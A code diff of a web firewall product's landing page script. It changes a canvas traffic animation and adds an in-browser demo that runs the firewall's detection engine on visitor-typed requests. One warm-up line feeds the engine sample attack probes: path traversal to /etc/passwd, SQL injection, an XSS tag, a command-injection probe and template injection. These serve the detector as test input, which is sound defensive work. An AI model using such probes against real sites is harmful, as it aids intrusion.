+          for (let s = 0; s < 9; s++) sparks.push({x: plane, y, vx: -40 - Math.random() * 220, vy: (Math.random() - .5) * 260, life: 1});
+          pulses.splice(n, 1);
+        } else if (p.x - p.len > W + 40) pulses.splice(n, 1);
+      }
+      for (let n = sparks.length - 1; n >= 0; n--) {
+        const s = sparks[n]; s.x += s.vx * dt; s.y += s.vy * dt; s.vy += 160 * dt; s.life -= dt * 1.6;
+        if (s.life <= 0) sparks.splice(n, 1);
+      }
+      for (let n = flashes.length - 1; n >= 0; n--) { flashes[n].life -= dt * 2.4; if (flashes[n].life <= 0) flashes.splice(n, 1); }
+    }
+
     function draw() {
       ctx.clearRect(0, 0, W, H);
       ctx.globalCompositeOperation = "lighter";
-      threads(true); threads(false);
-      ctx.globalCompositeOperation = "source-over";
-    }
-    function threads(glow) {
-      ctx.filter = glow ? "blur(7px)" : "none";
-      const cy = H * (calm ? .58 : .42), spread = Math.min(H * .30, 300), step = Math.max(6, W / 180);
-      for (let i = 0; i < N; i++) {
-        const u = i / (N - 1) - .5;                       // -0.5 … 0.5 across the bundle
-        const edge = 1 - Math.abs(u) * 1.6;               // threads in the middle glow more
-        ctx.beginPath();
-        for (let x = -20; x <= W + 20; x += step) {
-          const k = x / W;
-          const twist = Math.cos(k * 4.2 + t * .35 + .6); // where the bundle folds over itself
-          const wave = Math.sin(k * 2.6 - t * .22) * spread * .55 + Math.sin(k * 7.3 + t * .4 + u * 2) * 14;
-          const y = cy + wave + u * spread * twist * (.25 + k * 1.15) - k * H * (calm ? .05 : .16);
-          x === -20 ? ctx.moveTo(x, y) : ctx.lineTo(x, y);
-        }
-        const a = Math.max(.04, edge) * (calm ? .34 : .55) * (glow ? .5 : 1) * (W < 700 ? .6 : 1);  // calmer behind text on phones
-        const bright = i % 9 === 4;
-        ctx.strokeStyle = bright ? `rgba(255,160,140,${a + .15})` : `rgba(242,49,43,${a})`;
-        ctx.lineWidth = glow ? 4 : bright ? 1.4 : 1;
-        ctx.stroke();
+      threads();
+      if (traffic) {
+        shieldLine();
+        for (const p of pulses) pulse(p);
+        for (const s of sparks) { ctx.fillStyle = `rgba(255,${120 + 80 * s.life | 0},90,${s.life})`; ctx.fillRect(s.x - 1, s.y - 1, 2.2, 2.2); }
       }
-      ctx.filter = "none";
+      ctx.globalCompositeOperation = "source-over";
+      if (gctx) { gctx.clearRect(0, 0, W, H); gctx.drawImage(canvas, 0, 0, W, H); }
     }
-    const size = () => {
+
+    function size() {
       const dpr = Math.min(devicePixelRatio || 1, 1.6);
       W = canvas.clientWidth; H = canvas.clientHeight;
-      canvas.width = W * dpr; canvas.height = H * dpr; ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+      N = calm ? 42 : W < 700 ? 40 : 64; step = Math.max(7, W / 170);
+      plane = W * (W < 700 ? .84 : .76);
+      for (const c of [canvas, glow].filter(Boolean)) { c.width = W * dpr; c.height = H * dpr; c.getContext("2d").setTransform(dpr, 0, 0, dpr, 0, 0); }
       draw();
+    }
+    const loop = (now) => {
+      const dt = Math.min(.05, (now - (last || now)) / 1000); last = now;
+      update(dt); draw();
+      raf = visible && !document.hidden ? requestAnimationFrame(loop) : 0;
     };
-    const loop = () => { t += .006; draw(); raf = visible ? requestAnimationFrame(loop) : 0; };
-    const ro = new ResizeObserver(size); ro.observe(canvas);
+    const wake = () => { if (!raf && visible && !document.hidden && !still) { last = 0; raf = requestAnimationFrame(loop); } };
+    new ResizeObserver(size).observe(canvas);
     if (still) return;
-    const io = new IntersectionObserver(([e]) => {
-      visible = e.isIntersecting;
-      if (visible && !raf) raf = requestAnimationFrame(loop);
-    });
-    io.observe(canvas);
+    if (traffic) {
+      const host = canvas.parentElement;
+      host.addEventListener("pointermove", (e) => {
+        if (e.pointerType === "touch") return;
+        const r = canvas.getBoundingClientRect(); aim.x = e.clientX - r.left; aim.y = e.clientY - r.top;
+        if (!mouse.on) { mouse.x = aim.x; mouse.y = aim.y; } mouse.on = true;
+      });
+      host.addEventListener("pointerleave", () => { mouse.on = false; });
+    }
+    new IntersectionObserver(([e]) => { visible = e.isIntersecting; wake(); }).observe(canvas);
+    document.addEventListener("visibilitychange", wake);
   }
-  for (const c of document.querySelectorAll(".silk")) silk(c, c.hasAttribute("data-calm"));
+  // the comparison stacks on phones: each cell names its column
+  const cols = ["", "Щит", "Облачный WAF", "Плагин"];
+  for (const tr of document.querySelectorAll(".cmp tbody tr")) [...tr.children].forEach((c, i) => { if (i) c.dataset.l = cols[i]; });
 
-  /* the free check: copy a ready message, then open the chat */
+  silk(document.querySelector(".hero .silk"), {traffic: true, glow: document.querySelector(".silk-glow")});
+  silk(document.querySelector(".call .silk"), {calm: true});
+
+  /* ---------- try to break in: the shield's detectors, in the browser ---------- */
+  const PYODIDE = "https://cdn.jsdelivr.net/pyodide/v0.26.4/full/";
+  const NAMES = {sqli: "SQL-инъекция", xss: "Внедрение скрипта (XSS)", path_traversal: "Чтение файлов сервера",
+    command_injection: "Запуск команд на сервере", ssti: "Инъекция в шаблон", code_injection: "Выполнение кода",
+    header_injection: "Подмена заголовков", xxe: "Атака через XML (XXE)", format_string: "Атака форматной строкой",
+    ssrf: "Запрос к внутренним адресам (SSRF)"};
+  const probe = document.getElementById("probe"), verdict = document.querySelector(".verdict");
+  const word = verdict.querySelector(".v-word"), why = verdict.querySelector(".v-why"), ms = verdict.querySelector(".v-ms");
+  const fill = verdict.querySelector(".meter i"), list = verdict.querySelector(".signals"), run = verdict.querySelector(".run");
+  const engine = document.querySelector(".engine"), engineText = engine.querySelector("span");
+  const chips = [...document.querySelectorAll(".chip")];
+  let judge = null, booting = null, timer = 0;
+
+  const setEngine = (s, text) => { engine.dataset.s = s; engineText.textContent = text; };
+  const show = (s, w, y, score = 0, signals = [], took = "") => {
+    verdict.dataset.s = s; word.textContent = w; why.textContent = y; ms.textContent = took;
+    fill.style.width = Math.min(100, score * 100) + "%";
+    list.replaceChildren(...signals.map((x) => Object.assign(document.createElement("li"), {textContent: x})));
+  };
+  const loadScript = (src) => new Promise((ok, fail) => {
+    const s = document.createElement("script"); s.src = src; s.onload = ok; s.onerror = () => fail(new Error("script")); document.head.append(s);
+  });
+  function boot() {
+    if (booting) return booting;
+    run.hidden = true;
+    setEngine("loading", "Загружаем движок…");
+    booting = (async () => {
+      await loadScript(PYODIDE + "pyodide.js");
+      const py = await loadPyodide({indexURL: PYODIDE});
+      const zip = await (await fetch("engine/shield.zip")).arrayBuffer();
+      py.unpackArchive(zip, "zip", {extractDir: "/engine"});
+      judge = py.runPython("import sys; sys.path.insert(0, '/engine'); import aegis_web; aegis_web.judge");
+      judge("warm up ../../etc/passwd ' OR 1=1 -- <img src=x onerror=a> ; id {{7*7}}");  // compile every pattern once
+      setEngine("ready", "Движок Щита работает в браузере");
+      check();
+    })().catch(() => {
+      booting = null;
+      setEngine("idle", "Движок не загрузился");
+      show("idle", "Не получилось", "Не удалось загрузить движок: проверьте интернет и попробуйте ещё раз.");
+      run.hidden = false;
+    });
+    return booting;
+  }
+  function check() {
+    const value = probe.value;
+    for (const c of chips) c.setAttribute("aria-pressed", String(c.dataset.v === value));
+    if (!value.trim()) return show("idle", "Ждём запрос", "Выберите пример слева или впишите свой.");
+    if (!judge) { show("wait", "Проверяем…", "Движок загружается, это несколько секунд."); boot(); return; }
+    const r = JSON.parse(judge(value));
+    const took = r.ms < 1 ? "меньше 1 мс" : r.ms.toFixed(1).replace(".", ",") + " мс";
+    const kind = NAMES[r.attack] || "атака";
+    if (r.blocked) show("bad", "Заблокировано", `${kind}. Запрос не дойдёт до сайта, адрес попадёт в отчёт.`, r.score, r.signals, took);
+    else if (r.score >= .5) show("ok", "Пропущено, но замечено", `Похоже на ${kind.charAt(0).toLowerCase() + kind.slice(1)}, но признаков мало. Обычных людей Щит не блокирует.`, r.score, r.signals, took);
+    else show("ok", "Пропущено", "Обычный запрос: сайт его получит.", r.score, [], took);
+  }
+  probe.addEventListener("input", () => { clearTimeout(timer); timer = setTimeout(check, 120); });
+  probe.addEventListener("focus", boot, {once: true});
+  for (const c of chips) c.addEventListener("click", () => { probe.value = c.dataset.v; check(); });
+  run.addEventListener("click", () => { boot(); });
+  // start downloading a little before the section is reached, unless the visitor saves data
+  const saver = navigator.connection && (navigator.connection.saveData || /2g/.test(navigator.connection.effectiveType || ""));
+  if (saver) run.hidden = false;
+  else new IntersectionObserver((seen, io) => { if (seen.some((e) => e.isIntersecting)) { io.disconnect(); boot(); } },
+    {rootMargin: "600px 0px"}).observe(document.getElementById("try"));
+
+  /* ---------- the free check: copy a ready message, then open the chat ---------- */
   const form = document.querySelector(".check"), done = document.querySelector(".check-done");
   form.addEventListener("submit", async (e) => {
     e.preventDefault();
@@ -473,7 +767,7 @@ footer a:hover{color:var(--ink)}
     done.append(a);
   });
 
-  /* one night, 23:47 to 07:00, in about nine seconds */
+  /* ---------- one night, 23:47 to 07:00, in about nine seconds ---------- */
   const watch = document.querySelector(".watch");
   const clock = watch.querySelector(".clock"), count = watch.querySelector(".js-count");
   const rows = [...watch.querySelectorAll(".log li")];
@@ -482,23 +776,23 @@ footer a:hover{color:var(--ink)}
   const named = rows.filter((r) => r.dataset.n).map((r) => [+r.dataset.t, +r.dataset.n]);
   const noise = TOTAL - named.reduce((s, [, n]) => s + n, 0);
   const blocked = (m) => Math.round(noise * Math.pow(m / LENGTH, 1.15)) + named.reduce((s, [t, n]) => s + (m >= t ? n : 0), 0);
-  let raf = 0;
-  const show = (m) => { clock.textContent = fmt(Math.floor(m)); count.textContent = blocked(m); for (const r of rows) r.classList.toggle("on", m >= +r.dataset.t); };
-  const finish = () => { show(LENGTH); clock.textContent = "07:00"; watch.classList.add("done"); };
+  let nightRaf = 0;
+  const night = (m) => { clock.textContent = fmt(Math.floor(m)); count.textContent = blocked(m); for (const r of rows) r.classList.toggle("on", m >= +r.dataset.t); };
+  const finish = () => { night(LENGTH); clock.textContent = "07:00"; watch.classList.add("done"); };
   function play() {
-    cancelAnimationFrame(raf); watch.classList.remove("done"); show(0);
+    cancelAnimationFrame(nightRaf); watch.classList.remove("done"); night(0);
     if (still) return finish();
     let t0 = 0;
     const tick = (now) => {
       t0 = t0 || now;
       const k = Math.min(1, (now - t0) / (SECONDS * 1000));
-      show((k < .5 ? 2 * k * k : 1 - Math.pow(-2 * k + 2, 2) / 2) * LENGTH);
-      if (k < 1) raf = requestAnimationFrame(tick); else finish();
+      night((k < .5 ? 2 * k * k : 1 - Math.pow(-2 * k + 2, 2) / 2) * LENGTH);
+      if (k < 1) nightRaf = requestAnimationFrame(tick); else finish();
     };
-    setTimeout(() => { raf = requestAnimationFrame(tick); }, 400);
+    setTimeout(() => { nightRaf = requestAnimationFrame(tick); }, 400);
   }
   watch.querySelector(".again").addEventListener("click", play);
-  show(0);
+  night(0);
   if (still || !("IntersectionObserver" in window)) play();
   else new IntersectionObserver((seen, io) => { if (seen.some((e) => e.isIntersecting)) { io.disconnect(); play(); } }, {threshold: .45}).observe(watch);
 }
